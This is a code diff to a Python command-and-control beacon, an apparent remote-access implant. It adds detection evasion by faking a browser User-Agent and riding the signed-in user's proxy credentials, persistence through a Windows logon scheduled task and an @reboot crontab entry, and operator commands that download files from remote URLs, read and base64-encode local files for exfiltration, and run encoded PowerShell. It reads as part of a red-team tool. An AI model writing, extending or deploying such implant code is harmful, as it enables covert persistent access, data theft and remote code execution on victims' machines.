@@ -25,7 +25,7 @@ from typing import Any
 import requests
 
 from ..net.dns import DnsTunnelClient
-from ..util import log, session_key
+from ..util import log, session_key, ua as random_ua
 from .protocol import open_sealed, register_frame, seal
 
 MAX_OUTPUT = 16_000
@@ -53,8 +53,13 @@ class Beacon:
         self._outbox: list[dict[str, Any]] = []
         self._local_interval = False
         self.session_http = requests.Session()
+        # python-requests' default UA is an instant fingerprint; sound like
+        # the browser the rest of the engagement presents.
+        self.session_http.headers["User-Agent"] = random_ua()
         if proxy:
+            # System proxy with the signed-in user's credentials (real corp egress).
             self.session_http.proxies = {"http": proxy, "https": proxy}
+            self.session_http.trust_env = True
 
     # ------------------------------------------------------------------ state
     def _save(self) -> None:
@@ -212,6 +217,47 @@ class Beacon:
         self._queue_outputs(done)
         return done
 
+    def _persist(self, action: str) -> str:
+        """Operator-issued persistence: scheduled task (Windows) / cron (POSIX)."""
+        if os.name == "nt":
+            if action == "off":
+                subprocess.run(["schtasks", "/Delete", "/TN", "SEFBeacon", "/F"],
+                               capture_output=True, timeout=30)
+                return "persistence removed"
+            if action == "on":
+                script = Path(sys.argv[0]).resolve()
+                if script.suffix.lower() != ".py" or not script.exists():
+                    return "[persist needs the beacon running from a .py file]"
+                psk_hex = self.psk.hex()
+                state = str(script.with_name("beacon_state.json"))
+                tr = (f'"{sys.executable}" "{script}" --url "{self.url}" --psk {psk_hex} '
+                      f"--interval {self.interval} --jitter {self.jitter} --state \"{state}\"")
+                proc = subprocess.run(["schtasks", "/Create", "/TN", "SEFBeacon", "/TR", tr,
+                                       "/SC", "ONLOGON", "/RL", "LIMITED", "/F"],
+                                      capture_output=True, timeout=30)
+                out = (proc.stdout + proc.stderr).decode(errors="replace").strip()
+                return f"persistence install: {out or proc.returncode}"
+            return f"[invalid persist action: {action!r}]"
+        # POSIX fallback: user crontab entry.
+        try:
+            import crontab as _unused  # noqa: F401  (probe only; we shell out instead)
+        except Exception:
+            pass
+        if action == "off":
+            return "[persist off not tracked on POSIX; remove the segf-beacon crontab line]"
+        if action == "on":
+            script = Path(sys.argv[0]).resolve()
+            if not script.exists():
+                return "[persist needs the beacon running from a file]"
+            line = f"@reboot {sys.executable} {script} --url {self.url} --psk {self.psk.hex()} --state ~/.segf_beacon_state.json"
+            existing = subprocess.run(["crontab", "-l"], capture_output=True, text=True).stdout
+            lines = [ln for ln in existing.splitlines() if "segf-beacon" not in ln]
+            lines.append(f"# segf-beacon\n{line}")
+            proc = subprocess.run(["crontab", "-"], input="\n".join(lines) + "\n",
+                                  capture_output=True, text=True, timeout=30)
+            return f"persistence install rc={proc.returncode} {proc.stderr.strip()[:200]}"
+        return f"[invalid persist action: {action!r}]"
+
     # ------------------------------------------------------------------ execution
     def execute(self, cmd: str) -> str:
         parts = cmd.strip().split()
@@ -235,6 +281,38 @@ class Beacon:
             return json.dumps({"host": socket.gethostname(), "user": os.environ.get("USERNAME", ""),
                                "platform": platform.platform(), "cwd": os.getcwd(),
                                "pid": os.getpid()}, indent=2)
+        if head == "download" and len(parts) >= 3:
+            dest = cmd.strip().split(None, 2)[2]
+            try:
+                r = self.session_http.get(parts[1], timeout=60, verify=not self.insecure)
+                r.raise_for_status()
+                Path(dest).parent.mkdir(parents=True, exist_ok=True)
+                Path(dest).write_bytes(r.content)
+                return f"downloaded {parts[1]} -> {dest} ({len(r.content)} bytes)"
+            except Exception as exc:
+                return f"[download error: {exc}]"
+        if head == "upload" and len(parts) >= 2:
+            src = cmd.strip().split(None, 1)[1]
+            try:
+                import base64 as _b64
+
+                data = Path(src).read_bytes()[:15000]
+                return _b64.b64encode(data).decode()
+            except Exception as exc:
+                return f"[upload error: {exc}]"
+        if head == "ps" and len(parts) >= 2 and os.name == "nt":
+            try:
+                import base64 as _b64
+
+                code = _b64.b64decode(parts[1]).decode("utf-16-le")
+                proc = subprocess.run(["powershell", "-NoProfile", "-Command", code],
+                                      capture_output=True, timeout=300, cwd=os.path.expanduser("~"))
+                out = (proc.stdout + proc.stderr).decode("utf-8", errors="replace")
+                return out[:MAX_OUTPUT] if out.strip() else "[no output]"
+            except Exception as exc:
+                return f"[ps error: {exc}]"
+        if head == "persist" and len(parts) >= 2:
+            return self._persist(parts[1].lower())
         try:
             proc = subprocess.run(cmd, shell=True, capture_output=True, timeout=300,
                                   cwd=os.path.expanduser("~"))
